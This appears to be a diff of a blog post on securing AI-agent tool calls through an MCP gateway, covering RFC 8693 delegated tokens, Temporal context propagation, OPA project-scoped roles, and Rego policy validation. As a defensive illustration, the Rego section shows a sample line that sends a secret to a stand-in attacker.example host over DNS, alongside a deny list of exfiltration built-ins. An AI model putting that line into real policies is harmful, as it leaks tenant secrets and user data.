@@ -22,7 +22,7 @@ faqs:
     answer: "When tenants or operators can upload custom Rego policies to govern agent tool calls, the Rego AST must be statically validated at creation time to block outbound network and environment-discovery built-ins: specifically http.send (which allows a malicious Rego rule to exfiltrate the entire ABAC input—including tool arguments and user identity—to an external server during policy evaluation), net.lookup_ip_addr (which enables DNS-tunnel data exfiltration), and opa.runtime (which leaks host environment variables and server configuration)."
 ---
 
-In **[Post 1](/blog/multi-tenant-mcp-gateway-architecture-security-go/)** and **[Post 2](/blog/mcp-oauth2-three-legged-pitfalls-blast-radius-go/)** of this series, we isolated our Model Context Protocol (`MCP`) gateway into three doors, quarantined **OWASP MCP03 Tool Poisoning** payloads across all LLM vendors, and built a 5-state 3-legged OAuth `Grant` classifier.
+In **[Post 1](/blog/multi-tenant-mcp-gateway-architecture-security-go/)** and **[Post 2](/blog/mcp-oauth2-three-legged-pitfalls-blast-radius-go/)** of this series, we designed a Three-Door Model Context Protocol (`MCP`) gateway, quarantined **OWASP MCP03 Tool Poisoning** payloads across all LLM vendors, and built a 5-state 3-legged OAuth `Grant` classifier.
 
 Now consider what happens *after* a user authenticates—especially when an AI agent runs asynchronously inside a durable workflow engine (like Temporal), responds to a `@mention` in a public Slack channel, or wakes up at 8:00 AM on a cron schedule:
 
@@ -89,18 +89,18 @@ The minted RFC 8693 JWT binds both identities in standard claims:
 
 ### Extending an OIDC Bridge (Dex) vs. Running an Identity Microservice
 
-When we evaluated where to host RFC 8693 Token Exchange in an architecture that already uses **Dex** for federated OIDC login, we weighed two architectural options:
+When deciding where to host RFC 8693 Token Exchange in an architecture that uses an OIDC server (such as **Dex**, **Keycloak**, or **Ory Hydra**) for federated login, you have two main architectural options:
 
 | Approach | Pros | Cons |
 |---|---|---|
 | **Option A: Dedicated Identity Proxy Microservice (`agent-identity-svc`)** | Scales independently of agent workers; keeps custom Slack account-linking tables and OpenFGA tuple sync out of the core OIDC server | Introduces a second JWKS signing key authority and token-revocation boundary if it mints its own JWTs |
-| **Option B: Focused RFC 8693 Grant Inside Your OIDC Server (e.g., Dex Fork / Keycloak / Ory Hydra)** | Native OIDC compliance; single JWKS key ring; built-in `connID=local` impersonation support for background/Slack turns | Must keep application-specific logic (Slack user mapping, OpenFGA tuple sync) **out** of the OIDC server to avoid upstream merge conflicts |
+| **Option B: Focused RFC 8693 Grant Inside Your OIDC Server (e.g., Dex / Keycloak / Ory Hydra)** | Native OIDC compliance; single JWKS key ring; built-in impersonation support for background/Slack turns | Must keep application-specific logic (Slack user mapping, OpenFGA tuple sync) **out** of the OIDC server to avoid upstream merge conflicts |
 
-**Our architectural rule of thumb:** Keep the OIDC server (`Dex` / `Keycloak` / `Hydra`) strictly responsible for **standard OAuth 2.0 / RFC 8693 token minting andJWKS signing**, and keep **Slack identity mapping, workflow context propagation, and OpenFGA authorization checks** in your control-plane service layer.
+**Architectural rule of thumb:** Keep the OIDC server (`Dex` / `Keycloak` / `Hydra`) strictly responsible for **standard OAuth 2.0 / RFC 8693 token minting and JWKS signing**, and keep **Slack identity mapping, workflow context propagation, and OpenFGA authorization checks** in your control-plane service layer.
 
 ### Propagating the Delegated Token Across Durable Workflows (Temporal)
 
-In a Go runtime that executes multi-step agent turns over **Temporal**, HTTP request contexts (`r.Context()`) vanish as soon as a workflow activity crosses the Temporal server boundary. We use a custom Temporal `ContextPropagator` that serializes the verified `AgentDelegationContext` (carrying the short-lived delegated JWT and its `jti` audit ID) across workflow and activity headers so `PolicyEnforcingExecutor` and the MCP dialer always authenticate with the delegated token—and record `jti`, `sub`, and `act.sub` in the immutable audit diary.
+In a Go runtime that executes multi-step agent turns over **Temporal**, HTTP request contexts (`r.Context()`) vanish as soon as a workflow activity crosses the Temporal server boundary. Use a custom Temporal `ContextPropagator` that serializes the verified `AgentDelegationContext` (carrying the short-lived delegated JWT and its `jti` audit ID) across workflow and activity headers so `PolicyEnforcingExecutor` and the MCP dialer always authenticate with the delegated token—and record `jti`, `sub`, and `act.sub` in the immutable audit diary.
 
 ---
 
@@ -198,7 +198,7 @@ While OpenFGA checks relationship and delegation tuples, **Open Policy Agent (`O
 
 A classic multi-tenant authorization bug is passing a flat `input.user.roles: ["admin", "developer"]` list into OPA. Why is that broken? **Because a user who is `admin` in the `sandbox` project is NOT automatically `admin` in the `payments-prod` project!**
 
-In our OPA ABAC input contract, there is **no** flat tenant-wide role list. Instead, every evaluation receives:
+In a multi-project OPA ABAC input contract, avoid a flat tenant-wide role list. Instead, every evaluation should receive:
 - `input.current_project.name` and `input.current_project.role_name` (the caller's exact role *in the project this tool call is operating under*), plus
 - `input.user.projects[*]` (every project `{id, name, role_name}` the caller belongs to, for cross-project governance checks).
 
@@ -266,7 +266,7 @@ When your platform lets administrators or Terraform modules upload custom Rego p
 - If a Rego policy calls `net.lookup_ip_addr(sprintf("%s.attacker.example", [base64url.encode(input.tool.arguments.secret)]))`, it can exfiltrate data over DNS during policy evaluation.
 - If a Rego policy calls `opa.runtime()`, it can inspect the host process's environment variables.
 
-At policy-creation time, our Rego validator parses the Rego AST, enforces `package policy`, caps source size at `256 KB`, enables strict built-in errors with a **500ms evaluation timeout**, and **statically rejects any policy that references `http.send`, `net.lookup_ip_addr`, or `opa.runtime`**.
+At policy-creation time, your Rego validator should parse the Rego AST, enforce `package policy`, cap source size at `256 KB`, enable strict built-in errors with a **500ms evaluation timeout**, and **statically reject any policy that references `http.send`, `net.lookup_ip_addr`, or `opa.runtime`**.
 
 And what if a customer runs a polyglot agent written in Python or TypeScript outside the Go worker binary? Instead of adding a network round-trip on every tool call, an identity-first **Policy Sidecar (`localhost:9090`)** requests a Vault-signed transit JWT at boot, pulls delta policy updates (`GET /api/v1/sidecar/sync?since_version=42`) every 30 seconds, evaluates the exact same embedded Go OPA engine locally in **`~1ms`**, and asynchronously flushes batched `DecisionRecord` audit logs back to the control plane every 5 seconds.
 
@@ -291,7 +291,7 @@ When a Temporal Cron schedule fires at 8:00 AM with no human online, we distingu
 
 ---
 
-## 4. Where Our Architecture Still Needs Hardening (Next-Horizon Controls)
+## 4. Next-Horizon Hardening When Building From Scratch
 
 1. **Completing the Live Hot-Path Cutover from Raw Vault User Tokens to RFC 8693 `act` Claims Across All Legacy 3-Legged Vendors:** While internal MCP resource servers and OIDC-native custom MCP servers validate RFC 8693 delegated JWTs with `act` claims directly, external SaaS APIs (such as public GitHub.com or Linear's hosted API) still require their own vendor-issued OAuth bearer tokens at the final outbound hop. Keeping the RFC 8693 delegated JWT as the mandatory authorization envelope across all internal hops (`Gateway → Worker → ToolPolicyService → MCP Gateway`) and swapping in the vendor OAuth token *only* at the final `mcpdialer` egress boundary ensures full internal cryptographic delegation proof without breaking third-party SaaS APIs.
 2. **Automated Offboarding & Real-Time Revocation Push:** When an employee is deactivated in Okta or Entra ID, their active Slack-to-OIDC identity mapping and any scheduled cron delegation tuples in OpenFGA must be revoked immediately via SCIM / webhook events rather than waiting for refresh token expiry.
